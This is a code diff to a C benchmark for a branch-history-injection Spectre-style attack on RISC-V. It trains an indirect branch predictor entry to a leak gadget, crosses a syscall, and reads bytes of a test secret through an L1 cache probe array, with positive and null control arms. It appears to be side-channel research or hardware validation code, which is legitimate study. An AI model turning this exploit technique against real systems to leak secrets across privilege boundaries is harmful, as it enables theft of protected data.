@@ -10,6 +10,13 @@
  * branch chain, trains the shared ITT entry to a gadget, crosses a syscall
  * boundary, and the victim's indirect branch transiently redirects to it.
  * Multi-byte: the gadget leaks secret_str[leak_index].
+ *
+ * Transient isolation: training the attacker site architecturally executes its
+ * gadget, so probe[secret] is evicted from L1D AFTER training and BEFORE the
+ * trigger with unrolled congruent loads (no branches, so the injected GHR and
+ * the ITT redirect survive).  Scoring is L1-only: the inclusive L2 copy of the
+ * training residue remains, so only a transient L1 refill counts.  The null arm
+ * trains to gadget_null for specificity.
  */
 #include "bench.h"
 
@@ -38,16 +45,20 @@ static void gadget_null(void) {
   (void)t;
 }
 __attribute__((noinline))
-static void benign(void) { asm volatile("nop"); }
+static void benign(void) { /* minimal architectural call target */ }
 
 static void *tgt_attack;
 static void *tgt_victim;
 static sc_alias_t al;
 
 static inline void ctx_syscall(void) {
-  register long a7 asm("a7") = 172;
+#if defined(SC_POSIX_OS)
+  (void)getpid();
+#else
+  register long a7 asm("a7") = 172; /* getpid: harmless U->S/M->U round trip */
   register long a0 asm("a0") = 0;
   asm volatile("ecall" : "+r"(a0) : "r"(a7) : "memory");
+#endif
 }
 
 /* Inject a fixed branch history (the BHI primitive): a chain of taken
@@ -67,6 +78,8 @@ static void inject_round(const sc_geom_t *g) {
     inject_history();         /* attacker-controlled history */
     al.a(&tgt_attack);        /* train shared ITT entry to gadget */
   }
+  sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                * SC_PROBE_STRIDE], g);
   ctx_syscall();              /* cross-context: history must survive */
   inject_history();
   al.b(&tgt_victim);          /* victim mispredicts under injected history */
@@ -82,7 +95,7 @@ static int read_byte(int idx, const sc_geom_t *g, uint32_t tries,
   sc_score_reset(&atk);
   for (uint32_t t = 0; t < tries; t++) {
     inject_round(g);
-    sc_probe_array(probe_array, g, &atk, 0x2222 + t);
+    sc_probe_array_l1(probe_array, g, &atk, 0x2222 + t);
     atk.rounds++;
   }
   int best = sc_argmax(&atk);
@@ -117,7 +130,7 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array(probe_array, &g, &pos, 0xb0b + r);
+    sc_probe_array_l1(probe_array, &g, &pos, 0xb0b + r);
     pos.rounds++;
   }
   int pos_ok = pos.hits[expect] >= R / 2;
@@ -145,11 +158,11 @@ int main(void) {
     tgt_attack = (void *)gadget_secret;
     tgt_victim = (void *)benign;
     inject_round(&g);
-    sc_probe_array(probe_array, &g, &atk, 0x2222 + r);
+    sc_probe_array_l1(probe_array, &g, &atk, 0x2222 + r);
     atk.rounds++;
     tgt_attack = (void *)gadget_null;
     inject_round(&g);
-    sc_probe_array(probe_array, &g, &nul, 0x3333 + r);
+    sc_probe_array_l1(probe_array, &g, &nul, 0x3333 + r);
     nul.rounds++;
   }
   sc_decision_t d = sc_decide(&atk, &nul, expect, pos_ok);
